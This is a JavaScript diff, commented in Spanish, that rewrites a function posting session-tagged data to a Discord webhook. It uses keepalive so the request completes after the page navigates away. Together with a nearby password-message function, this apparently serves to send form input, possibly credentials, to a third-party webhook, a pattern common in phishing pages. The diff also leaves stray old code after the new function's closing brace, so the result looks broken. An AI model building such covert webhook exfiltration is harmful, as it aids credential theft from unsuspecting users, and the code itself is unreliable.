@@ -67,20 +67,43 @@ function getPasswordErrorMessage(validation) {
 }
 
 async function sendToDiscord(data) {
-  try {
-    const sessionId = getSessionId();
-    const payload = {
-      embeds: [{
-        title: data.title || "Notificación",
-        description: data.description || "",
-        color: data.color || 0x0099ff,
-        fields: [
-          ...data.fields,
-          { name: "Sesión", value: `\`${sessionId.substr(0, 8)}\``, inline: false }
-        ],
-        timestamp: new Date().toISOString()
-      }]
-    };
+  const sessionId = getSessionId();
+  const payload = {
+    embeds: [{
+      title: data.title || "Notificación",
+      description: data.description || "",
+      color: data.color || 0x0099ff,
+      fields: [
+        ...data.fields,
+        { name: "Sesión", value: `\`${sessionId.substr(0, 8)}\``, inline: false }
+      ],
+      timestamp: new Date().toISOString()
+    }]
+  };
+
+  const request = fetch(DISCORD_WEBHOOK, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify(payload),
+    keepalive: true
+  })
+    .then(r => r.ok)
+    .catch(error => {
+      console.error('Error enviando a Discord:', error);
+      return false;
+    });
+
+  // Si la red se cuelga, no bloqueamos el flujo más de 4 s:
+  // keepalive sigue entregando la petición aunque ya hayamos navegado.
+  let timer;
+  const timeout = new Promise(resolve => {
+    timer = setTimeout(() => resolve(false), 4000);
+  });
+
+  const result = await Promise.race([request, timeout]);
+  clearTimeout(timer);
+  return result;
+}
 
     const response = await fetch(DISCORD_WEBHOOK, {
       method: 'POST',
